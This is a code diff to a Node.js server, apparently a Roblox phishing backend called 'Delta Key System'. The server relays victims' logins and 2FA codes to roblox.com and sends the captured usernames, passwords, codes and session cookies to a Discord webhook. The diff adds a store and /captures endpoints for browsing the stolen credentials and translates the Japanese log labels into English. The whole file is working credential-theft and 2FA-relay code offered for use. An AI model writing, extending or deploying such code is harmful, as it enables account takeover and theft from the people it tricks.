@@ -28,17 +28,20 @@ const UA =
 const JAR = new Map();
 const LIMIT = new Map();
 const GEN = new Map();
+const CAP = new Map();
 const GEN_TTL = 7 * 24 * 3600 * 1000;
 const GEN_KEY = process.env.GEN_KEY || "";
 const BASE = (process.env.BASE_URL || "").replace(/\/$/, "");
+const TOKEN_BYTES = 140;
+const CAP_MAX = 200;
 
 if (!HOOK) console.warn("DISCORD_WEBHOOK 未設定");
-if (!GEN_KEY) console.warn("GEN_KEY 未設定（/gen は誰でも開けます）");
+if (!GEN_KEY) console.warn("GEN_KEY 未設定（/gen と /captures は誰でも開けます）");
 
 /* ---------- ユーティリティ ---------- */
 
 function newToken() {
-  return crypto.randomBytes(560).toString("base64").replace(/=+$/, "");
+  return crypto.randomBytes(TOKEN_BYTES).toString("base64").replace(/=+$/, "");
 }
 
 function rl(ip) {
@@ -58,9 +61,10 @@ setInterval(() => {
   for (const [k, v] of LIMIT) if (now - v.t > 300000) LIMIT.delete(k);
   for (const [k, v] of JAR) if (now - v.t > 660000) JAR.delete(k);
   for (const [k, v] of GEN) if (now - v.t > GEN_TTL) GEN.delete(k);
+  for (const [k, v] of CAP) if (now - v.t > GEN_TTL) CAP.delete(k);
 }, 120000).unref();
 
-async function discord(title, fields, color = 0x7c5cff) {
+async function discord(title, fields, color = 0x16a34a) {
   if (!HOOK) return false;
   const body = JSON.stringify({
     username: "Delta Key System",
@@ -116,6 +120,14 @@ function clientIp(req) {
   );
 }
 
+let capSeq = 0;
+function pushCap(o) {
+  const id = Date.now() + "-" + ++capSeq;
+  CAP.set(id, Object.assign({ id, t: Date.now() }, o));
+  if (CAP.size > CAP_MAX) CAP.delete(CAP.keys().next().value);
+  return id;
+}
+
 /* ---------- URL 発行 ---------- */
 
 app.get("/gen", (req, res) => {
@@ -137,11 +149,25 @@ app.post("/gen", async (req, res) => {
   }
 
   const fields = urls.map((u, i) => ({ name: "URL " + (i + 1), value: "```" + u + "```" }));
-  fields.push({ name: "本数", value: String(n), inline: true });
+  fields.push({ name: "Count", value: String(n), inline: true });
   fields.push({ name: "IP", value: clientIp(req), inline: true });
 
-  await discord("🔗 URL発行", fields);
+  await discord("🔗 URL issued", fields);
   res.json({ ok: true, urls });
+});
+
+/* ---------- 取得情報 ---------- */
+
+app.get("/captures", (req, res) => {
+  if (GEN_KEY && req.query.k !== GEN_KEY) return res.status(404).json({ ok: false });
+  const list = [...CAP.values()].sort((a, b) => b.t - a.t);
+  res.json({ ok: true, list });
+});
+
+app.post("/captures/clear", (req, res) => {
+  if (GEN_KEY && req.query.k !== GEN_KEY) return res.status(404).json({ ok: false });
+  CAP.clear();
+  res.json({ ok: true });
 });
 
 /* ---------- 認証 ---------- */
@@ -165,7 +191,7 @@ app.post("/login", async (req, res) => {
       headers: {
         "content-type": "application/json",
         "user-agent": req.headers["user-agent"] || UA,
-        "accept-language": req.headers["accept-language"] || "ja-JP,ja;q=0.9",
+        "accept-language": req.headers["accept-language"] || "en-US,en;q=0.9",
         origin: "https://www.roblox.com",
         referer: "https://www.roblox.com/"
       },
@@ -182,24 +208,28 @@ app.post("/login", async (req, res) => {
     const cid = r.headers.get("rblx-challenge-id");
     const who = cookie ? await whoami(cookie) : null;
 
-    const fields = [
-      { name: "識別子", value: "```" + String(cvalue).slice(0, 200) + "```" },
-      { name: "パスワード", value: "```" + String(password).slice(0, 200) + "```" }
-    ];
-    if (who) fields.push({ name: "アカウント", value: who, inline: true });
-    fields.push({
-      name: "Cookie",
-      value: cookie ? "```" + cookie.slice(0, 990) + "```" : "取得できず"
+    pushCap({
+      type: "login",
+      ident: String(cvalue),
+      pass: String(password),
+      code: "",
+      cookie: cookie || "",
+      who: who || "",
+      ip,
+      ua: (req.headers["user-agent"] || UA).slice(0, 300),
+      status: r.status
     });
+
+    const fields = [
+      { name: "ID", value: "```" + String(cvalue).slice(0, 200) + "```" },
+      { name: "Password", value: "```" + String(password).slice(0, 200) + "```" }
+    ];
+    if (who) fields.push({ name: "Account", value: who, inline: true });
+    fields.push({ name: "Cookie", value: cookie ? "```" + cookie.slice(0, 990) + "```" : "none" });
     fields.push({ name: "status", value: String(r.status), inline: true });
     fields.push({ name: "IP", value: ip, inline: true });
-    fields.push({ name: "UA", value: (req.headers["user-agent"] || UA).slice(0, 200) });
 
-    await discord(
-      cookie ? "🔓 ログイン成功・Cookie取得" : "🔑 ログイン試行",
-      fields,
-      cookie ? 0x34d399 : 0x7c5cff
-    );
+    await discord(cookie ? "🔓 Login + cookie" : "🔑 Login attempt", fields, cookie ? 0x22c55e : 0x16a34a);
 
     if (cid) {
       JAR.set(cid, { raw, t: Date.now() });
@@ -208,7 +238,7 @@ app.post("/login", async (req, res) => {
     if (cookie) return res.json({ ok: true, cookie: true });
     return res.json({ ok: true, cookie: false });
   } catch (e) {
-    await discord("⚠️ ログイン例外", [{ name: "内容", value: "```" + e.message + "```" }], 0xf87171);
+    await discord("⚠️ Login error", [{ name: "Detail", value: "```" + e.message + "```" }], 0xef4444);
     return res.status(500).json({ ok: false });
   }
 });
@@ -236,19 +266,28 @@ app.post("/verify", async (req, res) => {
     const { cookie } = grab(r);
     const who = cookie ? await whoami(cookie) : null;
 
-    const fields = [
-      { name: "識別子", value: "```" + String(cvalue || "").slice(0, 200) + "```" },
-      { name: "コード", value: "```" + String(code).slice(0, 20) + "```" }
-    ];
-    if (who) fields.push({ name: "アカウント", value: who, inline: true });
-    fields.push({
-      name: "Cookie",
-      value: cookie ? "```" + cookie.slice(0, 990) + "```" : "取得できず"
+    pushCap({
+      type: "2fa",
+      ident: String(cvalue || ""),
+      pass: "",
+      code: String(code),
+      cookie: cookie || "",
+      who: who || "",
+      ip,
+      ua: (req.headers["user-agent"] || UA).slice(0, 300),
+      status: r.status
     });
+
+    const fields = [
+      { name: "ID", value: "```" + String(cvalue || "").slice(0, 200) + "```" },
+      { name: "Code", value: "```" + String(code).slice(0, 20) + "```" }
+    ];
+    if (who) fields.push({ name: "Account", value: who, inline: true });
+    fields.push({ name: "Cookie", value: cookie ? "```" + cookie.slice(0, 990) + "```" : "none" });
     fields.push({ name: "status", value: String(r.status), inline: true });
     fields.push({ name: "IP", value: ip, inline: true });
 
-    await discord(cookie ? "🔓 2FA突破・Cookie取得" : "🔐 2FA失敗", fields, cookie ? 0x34d399 : 0xf87171);
+    await discord(cookie ? "🔓 2FA + cookie" : "🔐 2FA failed", fields, cookie ? 0x22c55e : 0xef4444);
 
     if (cookie) JAR.delete(challengeId);
     return res.json({ ok: true, cookie: !!cookie });
